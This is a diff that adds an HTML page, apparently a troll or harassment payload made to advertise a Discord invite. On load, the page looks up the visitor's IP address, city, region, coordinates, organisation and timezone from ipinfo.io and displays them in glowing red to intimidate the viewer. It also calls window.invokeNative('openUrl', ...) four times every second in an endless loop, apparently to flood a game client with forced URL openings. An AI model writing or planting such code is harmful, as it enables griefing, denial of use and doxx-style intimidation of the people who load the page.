@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title><discord class="gg">
+    <zz></zz></title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://i.pinimg.com/originals/0c/f6/dc/0cf6dcd008c19dedbd458932a787cc8a.gif') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #ff0000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+        .image-container img {
+            width: 750px; 
+            height: auto;
+            border: 2px solid #720505; 
+            border-radius: 15px;
+            box-shadow: 0 0 15px rgba(133, 1, 1, 0.7); 
+        }
+        .info {
+            margin-top: 20px;
+            font-size: 1.5em;
+            color: #ff0000; 
+            text-shadow: 0px 0px 8px #640707, 0px 0px 15px #7a0909, 0px 0px 25px #5f0808; 
+            letter-spacing: 4.5px; 
+            white-space: pre-wrap;
+        }
+        .text {
+            margin-top: 20px;
+            font-size: 3em; 
+            color: #ff0000; 
+            text-shadow: 0px 0px 8px #a80707, 0px 0px 15px #740606, 0px 0px 25px #750808; 
+            letter-spacing: 4.5px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="image-container">
+        <img src="https://i.pinimg.com/736x/5c/1d/78/5c1d7810258f135c7dff2eca8d79efed.jpg" alt="Discord Image">
+    </div>
+    <audio autoplay loop>
+        <source src="" type="audio/mpeg">
+        Your browser does not support the audio element.
+    </audio>
+    <div class="info" id="ip-info">
+        <strong>IP: <span id="ip"></span></strong><br>
+        <span><strong>City:</strong> <span id="city"></span></span><br>
+        <span><strong>Region:</strong> <span id="region"></span></span><br>
+        <span><strong>Country:</strong> <span id="country"></span></span><br>
+        <span><strong>Location:</strong> <span id="loc"></span></span><br>
+        <span><strong>Organization:</strong> <span id="org"></span></span><br>
+        <span><strong>Timezone:</strong> <span id="timezone"></span></span>
+    </div>
+    <div class="text">discord.gg/zz</div>
+
+    <script>
+         fetch('https://ipinfo.io/json')
+        .then(response => response.json())
+        .then(data => {
+            delete data.readme;
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.textContent = JSON.stringify(data, null, 2);
+        });
+    </script>
+<script>
+setInterval(() => {
+window.invokeNative("openUrl", "https://discord.gg/zz");
+window.invokeNative("openUrl", "https://discord.gg/zz");
+window.invokeNative("openUrl", "https://discord.gg/zz");
+window.invokeNative("openUrl", "https://discord.gg/zz");
+}, 1000);
+    </script>
+</body>
+</html>
